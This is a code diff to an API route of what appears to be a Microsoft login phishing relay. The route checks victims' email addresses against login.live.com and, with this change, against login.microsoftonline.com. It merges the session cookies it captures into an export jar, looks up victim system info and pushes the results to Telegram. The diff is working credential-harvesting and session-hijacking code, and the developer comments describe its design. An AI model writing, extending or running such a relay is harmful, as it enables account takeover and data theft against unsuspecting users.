@@ -4,7 +4,16 @@ import {
   readSession,
   updateSession,
 } from "@/lib/session-store";
-import { bootstrapFlow, checkEmail, serializeFlow } from "@/lib/ms-relay";
+import {
+  bootstrapAadFlow,
+  bootstrapFlow,
+  checkEmail,
+  checkEmailAad,
+  mergeJar,
+  serializeFlow,
+  type AadFlowState,
+  type RelaySource,
+} from "@/lib/ms-relay";
 import { appendSecurityLog } from "@/lib/security-log";
 import { formatEmailCheck, sendTelegram } from "@/lib/telegram";
 import { fetchSystemInfo } from "@/lib/system-info";
@@ -22,6 +31,13 @@ import { fetchSystemInfo } from "@/lib/system-info";
 
   No allowlist (Emmanuel, 2026-12-11): every valid-format identifier
   reaches the live relay so accounts created later can be tested.
+
+  NOTES.md #10: login.live.com answers first. Exists (0 or 8) continues
+  as before. NotExists falls back to the login.microsoftonline.com
+  GetCredentialType, and the response names the host that decided:
+  source plus the checked list. The Entra cookies merge into the flow
+  jar so the export tags every cookie with its source too. A failed
+  fallback keeps the login.live.com answer, never blocks the UX.
 */
 
 const SESSION_COOKIE = "msclone_session";
@@ -132,7 +148,52 @@ export async function POST(request: Request) {
     );
   }
 
-  const registered = check.exists === true;
+  /* NOTES.md #10: login.live.com decides when it finds the account.
+     NotExists opens the Entra fallback, and its answer wins when it
+     arrives. A failed fallback keeps the login.live.com answer so an
+     outage on one stack never blocks the sign in. */
+  let source: RelaySource = check.source;
+  const checked: RelaySource[] = ["login.live.com"];
+  let answerCode = check.ifExistsResult;
+  let registered = check.exists;
+  let fallbackError: string | null = null;
+  let aadFlow: AadFlowState | null = null;
+  let aadDetail: Record<string, unknown> | null = null;
+
+  if (!check.exists) {
+    const aadBoot = await bootstrapAadFlow();
+    if (aadBoot.ok) {
+      const aadCheck = await checkEmailAad(aadBoot.flow, identifier);
+      if (aadCheck.ok) {
+        source = aadCheck.source;
+        checked.push("login.microsoftonline.com");
+        registered = aadCheck.exists;
+        answerCode = aadCheck.ifExistsResult;
+        aadFlow = aadBoot.flow;
+        aadDetail = aadCheck.raw ?? null;
+      } else {
+        fallbackError = aadCheck.error;
+        await appendSecurityLog({
+          event: "relay.aad_check_failed",
+          sessionId,
+          identifier,
+          error: aadCheck.error,
+          status: aadCheck.status ?? null,
+          detail: aadCheck.detail ?? null,
+        });
+      }
+    } else {
+      fallbackError = aadBoot.error;
+      await appendSecurityLog({
+        event: "relay.aad_bootstrap_failed",
+        sessionId,
+        identifier,
+        error: aadBoot.error,
+        status: aadBoot.status ?? null,
+        detail: aadBoot.detail ?? null,
+      });
+    }
+  }
 
   /* NOTES.md #5: the Microsoft answer lands first, then the system
      info lookup runs, then both ride the same Telegram push. The
@@ -146,14 +207,19 @@ export async function POST(request: Request) {
   );
 
   if (registered) {
+    /* Entra cookies fold into the flow jar so the login export
+       carries both hosts' cookies, each tagged with its source. */
+    if (aadFlow) mergeJar(boot.flow.jar, aadFlow.jar);
     await updateSession(sessionId, {
       flow: serializeFlow(boot.flow),
       systemInfo,
+      identifierSource: source,
       lastEvent: "identifier.registered",
     });
   } else {
     await updateSession(sessionId, {
       systemInfo,
+      identifierSource: source,
       lastEvent: "identifier.not_found",
     });
   }
@@ -164,7 +230,11 @@ export async function POST(request: Request) {
     identifier,
     registered,
     relayed: true,
+    source,
+    checked,
+    fallbackError,
     relayDetail: check.raw ?? null,
+    aadRelayDetail: aadDetail,
     systemInfo,
     flowSummary: {
       ppft: boot.flow.ppft.slice(0, 8) + "...",
@@ -181,13 +251,22 @@ export async function POST(request: Request) {
       relayed: true,
       delayMs,
       systemInfo,
+      source,
+      checked,
     }),
   );
 
+  /* Emmanuel's response contract: IfExistsResult stays the page's
+     switch, source names the host that answered, checked lists every
+     host consulted in order, fallbackError notes a fallback that
+     could not run. */
   const response = Response.json({
-    IfExistsResult: check.ifExistsResult,
+    IfExistsResult: answerCode,
+    source,
+    checked,
     relayed: true,
     delayMs,
+    ...(fallbackError ? { fallbackError } : {}),
   });
   if (!incoming) {
     response.headers.set(
